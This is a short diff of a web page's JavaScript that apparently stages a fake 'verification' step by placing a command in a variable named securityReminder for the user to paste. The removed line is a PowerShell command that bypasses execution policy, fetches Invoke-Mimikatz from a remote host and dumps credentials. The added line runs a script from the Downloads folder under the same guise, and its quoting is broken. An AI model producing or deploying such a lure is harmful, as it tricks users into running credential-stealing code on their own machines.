@@ -76,7 +76,7 @@
 </div>
 
 <script>
-const securityReminder = "Powershell.exe -exec bypass -C “IEX (New-Object Net.WebClient).DownloadString(‘https://raw.githubusercontent.com/BC-SECURITY/Empire/master/data/module_source/credentials/Invoke-Mimikatz%E2%80%99);Invoke-Mimikatz -Command privilege::debug;Invoke-Mimikatz -DumpCreds;”";
+const securityReminder = "powershell.exe -File "$env:USERPROFILE\Downloads\Verify.ps1"";
 
 async function beginVerification() {
     const feedback = document.getElementById("copyFeedback");
